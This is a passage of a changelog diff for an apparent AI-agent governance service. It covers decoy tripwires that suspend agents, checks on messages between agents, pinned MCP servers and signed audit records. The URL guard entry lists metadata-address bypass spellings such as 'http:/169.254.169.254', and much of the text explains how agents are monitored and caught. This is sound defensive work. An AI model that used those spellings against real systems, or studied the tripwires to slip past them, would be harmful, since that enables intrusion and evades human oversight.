@@ -5,6 +5,807 @@ and a named test that runs in CI.
 
 ## Unreleased
 
+### Review of the URL guard and the no-approver hold
+- **`mcp` is a core dependency again.** `pv up` and `pv wrap` import it
+  while building the runtime, so a plain install (no extras) starts both.
+  `cryptography` still accepts Debian stable's 43.0.0, and this package
+  still does not pin PyJWT itself.
+  `tests/test_plain_install.py::test_pv_up_and_pv_wrap_start_without_extras`,
+  `tests/test_debian_pyjwt.py::test_cryptography_accepts_debian_stable_and_pyjwt_is_not_pinned`.
+- **`PV_NO_APPROVER_FALLBACK` is deny, the only mode, and the default.**
+  A `require_approval` stays a hold. It is not turned into an allow.
+  `allow` and `queue` are not modes. With no approver the reason says the
+  hold is not an allow; a pinned approver leaves the reason unchanged so
+  they can sign it. A hold becomes an allow only through that signed
+  approval. Startup states the mode.
+  `tests/test_no_approver_fallback.py::test_the_default_is_deny_and_keeps_the_hold`,
+  `::test_allow_is_not_a_mode`,
+  `::test_the_monitor_keeps_the_hold_when_an_approver_is_pinned`.
+- **The URL guard checks network schemes only, and does not resolve names.**
+  `http:/169.254.169.254`, `http:169.254.169.254` and a percent-encoded host
+  are the metadata address. `100.64.0.0/10` and `fec0::/10` are internal.
+  A bare IP under `host`, and a scheme-less URL under `base_url` or
+  `webhook_url`, are checked. An empty host is a block. `file:` and
+  `postgresql:` are not. The walk stops at 32 levels and does not block for
+  that. The sealed bound destination is not checked, so a private system of
+  record can still be allowed. Startup states the guard.
+  `tests/test_url_guard.py::test_internal_url_targets_are_denied`,
+  `::test_non_network_schemes_are_not_blocked`,
+  `::test_a_url_deeper_than_the_walk_is_not_blocked_for_depth`,
+  `::test_a_bound_private_destination_still_allows_and_can_mint`,
+  `tests/test_authorize_binding.py::test_a_private_bound_destination_still_mints`.
+- **`EvidenceAdapter` and `tools/run_adversarial.py` use that same path.**
+  The adversarial corpus includes the metadata spellings above.
+  `spec/adversarial/attack_corpus.py`.
+- **A held call through `pv wrap --server` says approving there is not built.**
+- **`Messages._post` scrubs the API key and URL password from every exception,
+  not only HTTP errors.**
+- **A sighting id is remembered for 30 days**, the same window as
+  `observed_at`.
+- **The comment above `OBSERVED_AHEAD_SECONDS` no longer describes a retry wait.**
+
+### pv wrap decides on the server (ADR 0069)
+- **`pv wrap --server` decides every call on your PrivateVault first**, as
+  the agent it knows (`PV_ENFORCE_URL`, `PV_API_KEY`, `PV_AGENT_ID`): an
+  agent suspended there is refused through `pv wrap`, and a planted value in
+  a call trips the tripwire, with no database shared between the two.
+  Without `--server`, `pv wrap` decides on its own machine, and its startup
+  line says a suspension made on a server does not reach it.
+  `tests/test_wrap_server.py::test_an_agent_suspended_through_the_api_is_refused_through_pv_wrap`,
+  `::test_a_planted_value_through_pv_wrap_trips_the_server`.
+- **The server's signed record is the one evidence trail.** The gateway
+  binds what it sends to the server's record and reports there what became
+  of the call (`POST /v1/outcome`). This machine's own decision runs after
+  the server allows, can only refuse, and seals nothing here; its refusal is
+  reported to the server's record as the call's outcome (refused, not sent).
+  `::test_the_servers_record_is_the_evidence_and_this_machine_only_refuses`,
+  `tests/connector/test_middleware.py::test_check_decides_and_seals_nothing`.
+- **A server that cannot be reached refuses every call**, and the startup
+  line says so; `--if-server-unreachable local` decides here instead,
+  without the server's suspensions or planted-value check, said at startup
+  and when it starts. A user name or password in the server's URL is shown
+  nowhere, not at startup and not in a refusal.
+  `::test_an_unreachable_server_refuses_unless_told_otherwise`,
+  `::test_a_url_is_shown_without_its_credentials`, `::test_server_flags_are_checked`.
+- **Not yet:** approving a held call through `pv wrap --server`, and the
+  same mode for the HTTPS egress gateway and the connector middleware.
+
+### Decoys on the agent's path (ADR 0068)
+- **An action carrying a planted value, decided through `POST /v1/decide`,
+  is refused before it runs, and the agent suspended in the same request.**
+  Values the bank owns (phone numbers, mailboxes, UPI IDs, account numbers,
+  record IDs, payout keys) are minted unique to each place they are planted
+  and kept as keyed hashes in a sealed registry (`PV_DECOYS_FILE`,
+  `PV_DECOY_KEY`). On `/v1/decide`, before the engine, a decide that uses
+  one in any field it supplies, or reads its store without being one of the
+  store's readers, is refused and the agent suspended: its next decide is
+  refused and its sealed ALLOWs no longer mint. Reading data directly is no
+  event. `pv wrap --server` decides every call on the server (below), so a
+  suspended agent is refused through it; `pv wrap` without it, the HTTPS
+  egress gateway and the connector middleware decide on their own machine
+  and see a suspension only through a database they share with the server.
+  `tests/test_decoys_api.py::test_a_decoy_suspends_the_agent_with_an_ordinary_reply`,
+  `::test_every_field_of_a_decide_is_scanned`,
+  `tests/connector/test_middleware.py::test_a_suspended_agent_is_refused_through_the_connector`.
+- **The reply never says why.** A tripped decide gets exactly what any
+  suspended agent gets (403, `authorization`, `AGENT_SUSPENDED: <agent> is
+  suspended`); a fault while looking and a request too large to check get
+  plain refusals that do not depend on what was planted; a quiet stop gets a
+  plain refusal too, though not an ordinary one, and the quiet agent can
+  tell which action it stopped; a malformed request is never a 500. The
+  reason is only in the incident log.
+  `::test_a_decoy_suspends_the_agent_with_an_ordinary_reply`,
+  `::test_a_malformed_request_cannot_test_values`,
+  `::test_a_fault_in_the_check_never_tells`.
+- **Values match however they are written**: reformatted, in other scripts'
+  digits, with invisible characters, %-encoded, "[at]", base64 or hex once,
+  split across fields. Every pattern is linear and a scan budget refuses
+  what it cannot finish; a decide that can mint a permit reads its repeated
+  arguments once, so a document meets the same budget either way.
+  `tests/test_decoy_matching.py::test_rewrites_still_match`,
+  `::test_the_worst_inputs_stay_fast`,
+  `tests/test_decoys_api.py::test_a_permit_path_decide_meets_the_same_budget`.
+- **The bank's own agents raise no alarm, narrowly.** A store's readers
+  read its decoys freely; a quiet rule stops one agent's capability on
+  named stores without an incident, up to an hourly cap.
+  `tests/test_decoys_api.py::test_reads_by_readers_pass_and_reads_by_others_fire`,
+  `::test_a_quiet_stop_is_narrow_and_capped`.
+- **The registry says nothing to whoever copies it.** Stores, readers, quiet
+  rules and decoys are sealed under a key derived from the decoy key, with a
+  check value; `pv decoys seal`, `show`, `quiet` and `scan` manage it.
+  `tests/test_decoys.py::test_the_sealed_registry_says_nothing`.
+- **Decoys drawn like real records.** Mint specs take names, cities,
+  formats, ID and account gaps from the bank's own data, require
+  `"owned": true` for contact details and `"reserved": true` or a live-account
+  file for accounts; in the lab, an attacker that filters out unusual rows
+  does no better than chance in either direction, measured on 2,000 real
+  and 100 planted rows per store (AUC 0.51; chance lands between 0.47 and
+  0.53), not on the ten planted leads one run steals.
+  `tests/test_decoy_lab.py::test_planted_rows_cannot_be_filtered_out`.
+- **A payout simulator and sightings.** Decoy payout keys lead to
+  `pv decoys simulator`, which knows them from its own file of salted
+  PBKDF2 hashes (a payout key must carry 128 bits of randomness) and answers
+  like a payout API (references shaped by mode, a drawn balance, reversals
+  that pay back, state across restarts). It blocks nothing and moves no
+  money; it reports each attempt's destination account in the background.
+  Sightings answer `202 {}` with a `decoys:report` key once they are
+  stored (`503` when nothing could be), are checked after the answer and
+  kept until they are, recorded once per `sighting_id`, may say when the
+  reporter saw them (`observed_at`, which the simulator sends, refused with
+  a `422` outside the last 30 days and the next 5 minutes), and join one
+  incident through a shared planted
+  place, agent, credential, payee or execution, not a client address, which
+  many clients share; incidents are read with a `decoys:read` key, as
+  chained, signed events timed to the microsecond.
+  `tests/test_decoy_simulator.py`,
+  `tests/test_decoys_api.py::test_sightings_say_nothing_back`,
+  `::test_incidents_join_by_any_link_and_outlast_a_day`,
+  `::test_an_address_two_touches_share_joins_nothing`,
+  `::test_a_sighting_that_cannot_be_recorded_can_be_sent_again`,
+  `::test_a_sighting_keeps_when_its_reporter_saw_it`,
+  `::test_decoy_events_are_signed_and_checked`.
+- **A suspended agent gets nothing.** `/v1/decide` and `/v1/authorize` refuse
+  an agent in `suspensions`, which the dispatcher and the signed revocation
+  list already did, and an ALLOW decided while the agent was suspended is
+  refused before it is sealed.
+  `tests/test_decoys_api.py::test_an_allow_decided_while_suspended_is_refused`.
+- **The report draft is for review, not a finding.** Built from the signed
+  events, it says what they show and the path each came from, names
+  destination accounts as unverified, gives when a report would be due if
+  the bank finds the incident reportable, and is never filed by PrivateVault.
+  It names its version, `spec` `pv-decoy-report/0.2`, whose fields
+  `observations`, `planted_in`, `destination_accounts` and `refused_actions`
+  were PR 297's `suggested_types`, `stores_that_leaked`, `attempted_payees`
+  and `blocked_decisions`, with `status` "draft for review: not filed, not a
+  finding". Its timeline gives every event its date and time in UTC and
+  IST, the time the suspension had been written, and when a reporter saw a
+  sighting. `tests/test_decoys_api.py::test_the_report_draft_is_for_review_not_a_finding`.
+- **One attempted payout, every step timed.**
+  `python examples/decoy_lab/payout_demo.py`: an agent's payout call through
+  PrivateVault is refused before it is made (the payout API receives
+  nothing), the agent is suspended in the same request, its next call is
+  refused, and the incident's signed events are verified, each step with
+  its time; `--measure N` times it over N agents (on a two-core machine,
+  in-process, four runs on one day: suspension written by a median 2.1 to
+  2.2 ms, timed once the write had returned; refusal at 3.6 to 4.0 ms; both
+  move with the machine's load).
+  `tests/test_decoy_lab.py::test_one_attempted_payout_never_executes`,
+  `::test_a_slow_suspension_write_shows_as_slow`.
+- **A lab.** `python examples/decoy_lab/run_lab.py` runs a scripted attacker
+  against a mock bank; the seconds it prints time the script, pauses
+  included, and say so. `tests/test_decoy_lab.py`.
+- `docs/DECOYS.md` is the operator guide. PR 295's single `decoys` key scope
+  and `pv-decoys/0.1` registries are refused: issue `decoys:report` and
+  `decoys:read` keys, and run `pv decoys seal`.
+
+### Approvals go to the person the chain acts for (ADR 0067)
+- **A rule can ask for the person a delegation chain acts for.** With
+  `"root_must_approve": true` on a rule and `root_approvers` in the approval
+  policy, an action held under a verified chain needs one approval from
+  someone named for the chain's root, plus everything the rule already
+  asked, from other people. Role holders alone are refused with
+  `APPROVAL_ROOT_REQUIRED` and nothing is spent. The flag only adds; without
+  a chain the rule is as before.
+  `tests/multi_agent_security/test_root_approval.py::test_role_holders_alone_cannot_approve_for_the_chain`,
+  `::test_the_flag_only_adds_an_approval`.
+- **A held decide says who may approve.** Under such a rule the 202 carries
+  `approval_needed`: the rule, the root, who may approve for it, and the
+  rule's count and roles. Channel holds follow the same rule.
+  `::test_api_hold_names_who_must_approve_and_only_they_can`,
+  `::test_a_channel_hold_under_a_chain_needs_the_root`.
+- The example approval policy asks for the root on payments.
+  `WHAT-WE-DO-NOT-CLAIM.md` no longer says delegation chains are unshipped.
+
+### The image runs what it ships
+- **The audit connector loads in the image.** It imported httpx, which only
+  the dev extra installs (mcp 2.x brings httpx2), so `python -m
+  agent_dna.audit_connector` failed in the image as the A2A gateway did; it
+  now uses httpx2, and the Docker job loads it.
+- **Shipped code imports only what the image installs.** Every package that
+  `agent_dna/` and `api/` import when a module loads must be in
+  `requirements.txt` or the Dockerfile's packages, or their dependencies,
+  with two named exceptions. It would have caught both.
+  `tests/test_image_dependencies.py::test_shipped_code_imports_only_what_the_image_installs`,
+  `::test_negative_control_dev_only_import`.
+- ADRs 0063 and 0065 are accepted.
+
+### Documentation layout
+- The root README is the short entry: what the service is, how to run it,
+  the security boundary, the measured decide-path numbers, and the limits.
+- `ARCHITECTURE.md` is `docs/architecture/DECISION-PATH.md`. Generated HTML
+  pages are under `docs/generated/`. One-reader and pre-change writeups
+  were removed. The decision records in `docs/adr/` are unchanged.
+
+### Envelope custody, a decide-path load harness, and a smaller tip (ADR 0066)
+- **Signing seeds can be wrapped at rest.** `PV_KEY_CUSTODY` selects a
+  local scrypt file, an AWS KMS data key, or HashiCorp Vault Transit.
+  `custody:<name>` on the receipt key or the ML-DSA key unwraps that
+  seed in process. The file holds ciphertext. Rotation keeps retired
+  public keys so older records still verify.
+  `tests/test_envelope_custody.py::test_rotation_keeps_old_records_verifiable`,
+  `::test_aws_kms_envelope_wraps_with_a_data_key_and_fails_closed`,
+  `::test_vault_transit_does_not_log_or_raise_the_token`.
+  The AWS and Vault tests use stand-in clients. The seed is in memory
+  while the signer lives. `rotate_and_record` still does not install a
+  new seed.
+- **A log can replace the synthetic drift profile.** `PV_PROFILE_TRACES`
+  fits the scorer from a file. Label fields and blocked outcomes are
+  left out. A file that yields nothing refuses to start instead of
+  falling back. No accuracy number is produced.
+  `tests/test_profile_calibration.py::test_operator_log_withholds_labels_and_blocked_actions`.
+  The default profile is still the synthetic one.
+- **`POST /v1/decide` has a Locust harness** (`benchmarks/locustfile.py`).
+  One measured run is in `docs/benchmarks.md`. It is not a capacity claim.
+- **The coding-agent demo takes the scorer out of the calibration pair.**
+  `_train_scorer` now returns the scorer and its calibration record.
+  `end_to_end_coding_agents_demo.py` uses the scorer.
+- **The examples extra no longer locks vulnerable orjson.** LangGraph
+  1.3.2 and LangSmith 0.16.12 depend on meteorjson. pip-audit on the
+  locked extras is clean.
+- **`data/amlsim/transactions.csv` is no longer in the tip.**
+  `tools/generate_amlsim_sample.py` writes a synthetic stand-in with
+  the same columns. It is not the AMLSim dataset. History still holds
+  the old file and the Rust build artifacts until
+  `scripts/purge-history.sh --apply`, which the owner runs and which
+  does not push.
+
+### The only path between agents (ADR 0065)
+- **A message carries its decision.** An allowed `channel.write` returns its
+  signed record: the permit. `MessageReceiver` accepts a message only with a
+  permit signed by a pinned key, for exactly that channel and body, decided in
+  the last five minutes and never accepted before, and keeps a signed,
+  hash-chained `pv-message-receipt/0.1` of everything it was handed, in its
+  own key. `channel.read` lets only a reader the channel names read.
+  `tests/test_message_permits.py::test_a_permit_admits_its_message_once`,
+  `::test_a_permit_for_other_bytes_is_refused`,
+  `::test_only_a_named_reader_may_read_a_channel`.
+- **A2A goes through a gateway.** `python -m agent_dna.a2a gateway` decides
+  every message (`channel.write`, forwarded with its permit), task lookup
+  (`channel.read`) and answer, streamed ones one by one (the peer's own
+  write), and refuses push notification settings and unknown methods;
+  `A2AReceiver` in front of the peer refuses anything without a permit.
+  `tests/test_a2a.py::test_a_message_goes_through_the_gateway`,
+  `::test_a_message_around_the_gateway_is_refused_at_the_peer`,
+  `::test_streamed_answers_are_checked_one_by_one`.
+- **Claude Code subagent hand-offs are checked messages** (plugin 0.9.0):
+  `Task`, `Agent` and `SendMessage` are `channel.write`, and the answer is
+  checked on its way back.
+  `tests/test_claude_code_plugin.py::test_a_hand_off_to_a_subagent_is_a_checked_message`.
+- **Shared stores are channels.** `pv wrap --store` decides a memory or
+  vector store's writes and reads as channel writes and reads; other tools
+  are refused. `tests/test_stores.py::test_a_store_is_a_channel_end_to_end`.
+- **Helm locks agents down to the gateway.** `a2aGateway.enabled` runs the
+  gateway; `agentLockdown.enabled` puts a NetworkPolicy on agent pods; both
+  rendered and schema-checked in CI, with their refusals.
+- **`pv channels coverage`**: "N delivered, N decided, 0 went around",
+  verifying both chains. `tests/test_coverage.py`.
+- **SDKs and framework hand-offs.** `sdk/typescript` sends and receives with
+  permits and agrees with Python on real PrivateVault permits; OpenAI Agents
+  SDK, LangGraph, CrewAI and Google ADK hand-offs in `agent_dna/handoffs.py`.
+  `tests/test_sdk_vectors.py`, `tests/test_handoffs.py`.
+
+### Agents that talked count as one party (ADR 0063, part 2)
+- **A checker in contact with the maker cannot approve.** With lineage on and
+  `PV_CHANNELS_FILE` set, an approve by an agent joined to the maker by any
+  chain of channel contact in the window is refused with
+  `LINEAGE_MAKER_CHECKER_IN_CONTACT`, naming the chain; the initiate stays
+  open for anyone outside the party. Shadow mode reports it.
+  `tests/test_channels.py::test_a_checker_in_contact_with_the_maker_is_refused`,
+  `::test_contact_through_a_third_agent_counts`,
+  `::test_contact_outside_the_window_does_not_count`.
+- **Quorums can require distinct parties.** `"require_distinct": {"party": 2}`
+  is measured, not declared: voters who talked count once, and a voter in
+  the initiator's party counts for none. A roster that needs it without
+  channels refuses startup. `::test_quorum_voters_who_talked_count_once`,
+  `::test_a_roster_that_needs_parties_needs_channels`.
+
+### Agent messages are actions (ADR 0063, part 1)
+- **`PV_CHANNELS_FILE` pins every channel agents may write to**: a message to
+  another agent, a note to a later run, a post to a shared store. A write is
+  `channel.write` on `/v1/decide`, granted and decided like any action, then
+  checked: unknown channels and writers, oversize bodies, lone surrogates and,
+  on a text channel, JSON numbers past `max_numbers` are refused.
+  `tests/test_channels.py::test_an_unpinned_channel_is_refused`,
+  `::test_numbers_on_a_text_channel_are_refused`, `::test_a_lone_surrogate_is_not_text`.
+- **Text is normalized, not refused**: strings are NFC before anything reads
+  them, and Hindi, Persian and emoji pass; hidden characters, numbers written
+  out by the hundred and long encoded runs are held for a person, and a signed
+  approval for exactly that write lifts the hold once.
+  `::test_hindi_and_emoji_pass_a_text_channel`,
+  `::test_a_hidden_character_is_held_and_a_person_can_approve_it`.
+- **Every write is a signed `pv-channel-event/0.1`** in one hash chain, exported
+  without content by `GET /v1/channels/events`; contact between writer and
+  readers is recorded before the decision is sealed.
+  `::test_every_write_is_a_chained_signed_event`,
+  `::test_contact_is_recorded_for_writes_that_may_be_delivered`.
+- **Kept messages need retention and their own key**: `"keep": "bytes"`
+  requires `keep_days`; kept messages are read or erased one at a time with a
+  new `messages` key scope that full and audit keys do not include, and every
+  read and erasure is an event.
+  `::test_kept_messages_expire_and_need_the_messages_scope`.
+
+### The report check page (ADR 0062)
+- **`verify.html` in every `pv mcp report` folder**: dropped on it, the folder
+  is checked in the reviewer's browser with nothing installed. Every ledger
+  gets `tools/verify_records.py` checks 1-11 with the same verdict and output,
+  line for line; the allowlists get `pv mcp check`'s rules, when the report
+  was made and today; `launches.csv` and `report.json` must list exactly the
+  launches the signed records hold. Keys the reviewer holds can replace the
+  folder's.
+  `tests/demos/test_mcp_control_demo.py::test_the_report_check_page_finds_the_report_in_order`,
+  `::test_the_report_check_page_finds_each_change`.
+- **The page answers as the Python does**: its code and the Python run on the
+  same spec vectors, signed and fuzzed ledgers, near-JSON strings, floats,
+  allowlists, envelopes, crafted Ed25519 signatures and altered ML-DSA-65
+  signatures, with the same verdicts and outputs required.
+  `tests/test_browser_check.py::test_fuzzed_ledgers_check_the_same`,
+  `::test_json_is_read_as_python_reads_it`, `::test_ed25519_answers_as_libsodium`,
+  `::test_mldsa_answers_as_cryptography`, `::test_allowlists_check_as_pv_mcp_check`.
+- **It loads and sends nothing**: one file, a Content-Security-Policy of
+  `default-src 'none'` that admits only its own scripts and style by hash, and
+  folder content shown only as text. Its cryptography is @noble/hashes,
+  @noble/curves and @noble/post-quantum at pinned versions, rebuilt in CI to
+  the committed bytes; `docs/mcp-control/verify.html` is the published page.
+  `tests/test_browser_check.py::test_the_page_can_load_and_send_nothing`,
+  `::test_the_published_page_is_this_versions`, `::test_the_bundled_cryptography_is_pinned`.
+
+### A public fingerprint log for MCP packages (ADR 0061)
+- **The log** (`python -m agent_dna.mcp_control.fingerprint_log serve`)
+  records each npm package version once: it fetches the version from the
+  registry itself, checks the tarball against the registry's own integrity
+  and shasum, and appends the entry to an RFC 9162 tree under a
+  `pv-checkpoint/2` signed Ed25519 + ML-DSA-65. Nobody submits hashes; the
+  first answer stands.
+  `tests/test_fingerprint_log.py::test_log_records_what_the_registry_serves_once`,
+  `::test_log_refuses_what_the_registry_cannot_vouch_for`.
+- **Every answer is proved**: an inclusion proof against a signed
+  checkpoint, consistency proofs between trees, up to 2,000 packages per
+  request against one checkpoint; ADR 0054 witnesses countersign the
+  checkpoints and refuse a rewritten history.
+  `::test_log_answers_a_batch_against_one_checkpoint`,
+  `::test_log_is_witnessed_and_a_rewritten_history_refused`.
+- **`pv pin log URL --key HEX`** makes every npm install check every package
+  in its tree against the log, verifying signature, inclusion and that the
+  log only appended since the tree this machine last saw; a different hash
+  is refused and nothing is pinned. Private packages are never looked up;
+  `--min-age DAYS` refuses versions too new; an unreachable log fails
+  closed unless `--no-log`.
+  `::test_pin_refuses_bytes_the_log_did_not_record`,
+  `::test_pin_never_asks_the_log_about_private_packages`,
+  `::test_pin_waits_until_versions_are_old_enough`,
+  `::test_pin_refuses_a_wrong_key_and_fails_closed_without_the_log`.
+
+### pv pin: each MCP server runs only from the files it was pinned to (ADR 0060)
+- **`pv pin add <name> -- npx -y <package>`** (or `uvx <tool>`) installs the
+  server into `~/.privatevault/pins/installs/<name>/<version>/` with install
+  scripts off, fingerprints every file, its dependencies included, makes the
+  folder read-only and pins it in a list signed Ed25519 + ML-DSA-65 by keys
+  pv makes for the machine.
+  `tests/test_mcp_pins.py::test_pin_npm_installs_read_only_and_starts_only_from_its_files`,
+  `::test_pin_uvx_runs_a_console_script_from_its_folder`,
+  `::test_pin_install_scripts_stay_off`.
+- **`pv wrap --name <name> --pin`** starts it only from those files, with the
+  pinned command; a changed file or command is refused and recorded, the
+  refusal naming no argument. Given a command after `--`, it pins the server
+  the first time it starts.
+  `::test_pin_refuses_a_changed_byte_and_a_changed_command`,
+  `::test_pin_on_first_use_from_pv_wrap`.
+- **`pv pin update <name>`** installs the newest files beside the pinned
+  ones, shows the version, the packages changed, added and removed and both
+  fingerprints, and switches only on consent. The same package installs to
+  the same files, so nothing changed reads as such.
+  `::test_pin_update_shows_the_change_and_needs_consent`,
+  `::test_pin_installs_are_reproducible`.
+- **`pv pin list`, `check`, `remove`**, and `--artifact` for a local server,
+  whose folder pv never deletes. `::test_pin_cli_list_check_remove`,
+  `::test_pin_local_needs_its_folder_and_never_deletes_it`.
+
+### MCP Control: MCP servers run only as a signed allowlist approves them (ADR 0059)
+- **`pv mcp approve`** fingerprints a server's install folder: a SHA-256 over
+  every file, folder, link and executable bit, refusing links that lead
+  outside it. **`pv mcp sign`** signs the list Ed25519 + ML-DSA-65 with
+  AppSec's own keys (`pv mcp keygen`), for 30 days by default.
+  `tests/test_mcp_control.py::test_fingerprint_changes_with_any_change`,
+  `::test_allowlist_refuses_the_ed25519_half_alone`.
+- **`pv wrap --allowlist --trust`** starts the approved command only when the
+  list verifies, is in force and the files match. A changed byte, an
+  unlisted server, an expired or edited list, a command typed after `--` and
+  code-loading variables are refused, and the server never starts.
+  `::test_wrap_refuses_a_changed_byte_and_never_starts_it`.
+- **Every launch decision is a signed record** in the server's ledger
+  (`mcp-launch.<name>`), with the reason, both fingerprints, the list's hash
+  and the machine. `::test_wrap_starts_the_approved_server_and_records_it`.
+- **`pv mcp report`** writes the client's evidence: the approved catalog,
+  every launch, and each ledger whole, checked by the standalone verifier.
+  `::test_report_shows_every_launch_and_verifies`.
+- **The report cannot be misread.** Each launch names the allowlist it was
+  checked against by content hash, so a refusal under an expired or edited
+  copy shows as such; `--other-allowlist` names and ships those copies.
+  Each ledger says what its records are (launch decisions, tool-call
+  decisions, execution records). `launches.csv` gives each launch's full
+  record hash and decision ID with the file and line of its record.
+  `--show-as REAL=SHOWN` gives a path or machine name a display name on the
+  page only; the evidence keeps the real values. Launches are listed by their
+  records' own time, finer than the second the page shows, so two servers'
+  launches in one second cannot swap.
+  `::test_report_names_the_allowlist_each_launch_was_checked_against`,
+  `::test_report_display_names_change_the_page_only`,
+  `::test_report_orders_launches_by_their_records_time`.
+- **`python -m demos.mcp_control`**: the whole story offline in about 15
+  seconds. `tests/demos/test_mcp_control_demo.py`.
+
+### Every record post-quantum, and ML-DSA signs in Rust (ADR 0058)
+- **ML-DSA-65 signs in Rust** when the `pv_runtime` wheel is installed:
+  libcrux-ml-dsa, pinned, with AVX2 or NEON code picked at run time
+  (`rust/src/mldsa.rs`). Measured here, a signature takes 201 µs against
+  OpenSSL's 1,024 µs. The same seed gives the same key in both, OpenSSL
+  checks every signature before it is used, and `PV_MLDSA_BACKEND`
+  (`auto`, `rust`, `openssl`) chooses; `GET /` says which signs.
+  `tests/test_rust_mldsa_parity.py`, `rust/tests/mldsa.rs`.
+- **`PV_HYBRID_RECORDS=1` signs every decision record and execution event
+  Ed25519 + ML-DSA-65** (the bound envelope of ADR 0051), so each record is
+  post-quantum evidence on its own. `verify_records.py` checks both halves
+  of a hybrid record envelope, `--trusted-pq-key-id` pins its ML-DSA key,
+  and `--require-hybrid-records` fails any record signed Ed25519 alone;
+  `/v1/authorize` and `/v1/verify` check both halves too. Off by default.
+  `tests/test_hybrid_records.py`.
+- Measured with `tools/bench_record_signing.py` on a two-core machine: a
+  hybrid record adds 0.87 ms at the median in Rust, 1.45 ms through
+  OpenSSL, and stores 14.4 KB per decision against 2.3 KB.
+- The recorder no longer keeps every envelope in memory: past the 4,096
+  most recent they are read back from the store. A hybrid envelope is about
+  11 KB. `tests/test_hybrid_records.py::test_a_restarted_recorder_loads_no_envelopes_into_memory`.
+- **The live demo signs every record hybrid**, and the auditor's check on its
+  end screen requires it. **The Claude Code plugin (0.8.0)** accepts a
+  hybrid record by its Ed25519 half; `pv up` keeps records Ed25519 until
+  installed plugins are 0.8.0. `tests/test_signed_decisions.py::test_hook_accepts_a_record_signed_hybrid`.
+- Permits stay Ed25519: one use within 60 seconds, and an ML-DSA signature
+  would push the permit header to about 8 KB.
+
+### Real agents leave a log an auditor can check
+- **The live refund demo** (`demos/live_checkout`), where a real Claude
+  agent works fifteen refund requests, now runs with its decision log signed
+  Ed25519 + ML-DSA-65, a checkpoint every second, and two more services: a
+  log witness that pins both of the log's keys, and the publisher that
+  takes each checkpoint to it (`make up` starts all five; Docker Compose
+  too). Before, its API had no decision-signing key at all: records carried
+  no envelopes and checkpoints went unsigned.
+- At the end of every run the end screen checks the decision log as an
+  auditor would: the signed export, the envelopes and the newest witnessed
+  checkpoint through `tools/verify_records.py` with both keys and the
+  witness pinned, then the same with one byte changed. It measures how
+  soon each decision was under a witnessed checkpoint (scripted run here:
+  within 1.1 s, median 0.8 s) and the decide round trips the agent saw
+  (median 5 ms). Saved with the run, replayed with it; `make audit` runs it
+  alone. The opt-in real-model test asserts the same.
+- **`pv up`** makes an ML-DSA-65 key beside its Ed25519 one on first run and
+  signs a checkpoint every second, so a developer's own Claude Code sessions
+  are logged the same way. **`pv verify`** fetches the signed export,
+  envelopes and newest checkpoint, runs the standalone verifier with the
+  keys pinned and against the checkpoint it verified last, and keeps the
+  newest: each run shows the log only grew since the one before.
+- Found running it on a Mac: `make up` regenerated a run directory whose
+  services were still running. They kept their ports with the old keys,
+  answered the new services' health checks, and refused the agent's new key
+  (401). Bootstrap now stops a run directory's services before regenerating
+  it (checking each pid is still one of them), and `services.sh` refuses to
+  start while another process holds a demo port, naming the command that
+  finds it. The Anthropic client reads `ANTHROPIC_WORKSPACE_ID` and
+  `ANTHROPIC_EXTRA_HEADERS` itself, so the opt-in real-model tests and the
+  ablation work with a key that needs a workspace, as `agent.py` did.
+- Tests: `tests/demos/test_live_checkout.py` (the check passes, fails on a
+  changed byte, every record witnessed within 5 s; replay; a missing
+  publisher reported, not waited on; the client's workspace),
+  `tests/demos/test_live_checkout_bootstrap.py` (old services stopped, a
+  reused pid left alone, a taken port refused), `tests/test_pv_verify.py`
+  (keys, checkpoints, pass, growth, a replaced log refused, no verifier, no
+  server).
+
+### Export manifests and counterparty acknowledgements are signed hybrid (ADR 0057)
+- **The evidence kept longest stayed Ed25519.** Checkpoints and witness
+  cosignatures carried a bound Ed25519 + ML-DSA-65 signature; export
+  manifests (this file is the one exported, when, for whom) and
+  counterparty acknowledgements (I hold checkpoint X) did not, though a
+  forger with a future quantum computer could make either then and date it
+  now. Export manifests also had no producer outside tests and no
+  standalone check.
+- `agent_dna.pq_signing.sign_evidence` signs all four: bound hybrid when the
+  signer holds an ML-DSA key, else Ed25519. `agent_dna.checkpoint.envelope_problem`
+  checks any of them under the rules of ADRs 0050 and 0051; a pinned ML-DSA
+  key refuses one stripped back to Ed25519.
+- `GET /v1/audit/export/signed` (audit or full scope) returns one zip:
+  `records.jsonl`, the bytes `GET /v1/audit/export` returns, and
+  `manifest.json` with its SHA-256, record count, time and requesting key,
+  signed by the service. 503 without a signing key.
+- `tools/verify_records.py --manifest` (check 16, CUSTODY) checks the file's
+  SHA-256 and record count and the manifest's signature like a checkpoint's,
+  `--trusted-pq-key-id` included; `--trusted-key` may come with `--manifest`
+  alone. Synced to drp-spec, pin updated.
+- `verify_export_manifest(..., trusted_pq_key_ids=...)` reports
+  `post_quantum_verified`; `verify_acknowledgement(..., holder_pq_key_ids=...)`
+  refuses an Ed25519-only acknowledgement under a pin. Existing Ed25519
+  manifests and acknowledgements still verify unpinned.
+- Measured: about 1 ms to sign one hybrid (median), 11.4 KB instead of
+  about 0.7 KB. Nothing on the decision path changes.
+- `tools/verify_records.py` crashed with a traceback and no verdict on JSON
+  nested too deep to parse (records, envelopes, a checkpoint); every input
+  now fails as invalid.
+- Tests: `tests/test_hybrid_evidence.py` (39: both halves, stripped,
+  re-paired and tampered signatures, edited manifests, the standalone
+  verifier against the library, the route, acknowledgements, nested JSON).
+
+### Every decision under ML-DSA within a second, decision latency unchanged (ADR 0056)
+- **Checkpoints re-read the whole log.** Each one exported and re-hashed
+  every record: 374 ms at 23,000 records with decisions stalling behind it,
+  1.2 to 1.4 s at 100,000. ML-DSA covers a decision only from the next
+  checkpoint someone else holds, so the window was the publisher's interval.
+  Signing every decision with ML-DSA instead measured +1.4 ms p50, +4 ms
+  p99 and five times the storage; rejected.
+- `agent_dna/log_tree.py` keeps the RFC 9162 tree as records arrive: a
+  trigger queues each insert, one sequencer gives queued records their
+  leaves and stores every complete subtree's root. Checkpoints and
+  inclusion and consistency proofs come from it at a cost that does not
+  grow with the log; they equal what the export-based code produced.
+- **A latent PostgreSQL bug, fixed.** Sequence numbers are handed out at
+  insert and transactions commit in any order, so a checkpoint could cover
+  seq 101 before 100 committed, and the next one, ordering by seq, read as
+  a rewrite to witnesses and the verifier. Leaf order is now the
+  sequencer's: a late commit takes the next leaf. Exports follow leaf order
+  (on SQLite, unchanged). Existing logs are queued once in seq order, so
+  earlier checkpoints still verify.
+- `PV_CHECKPOINT_EVERY=1` (with `PV_CHECKPOINT_EVERY_RECORDS`, default 1000)
+  signs a version 2 checkpoint every second, served at
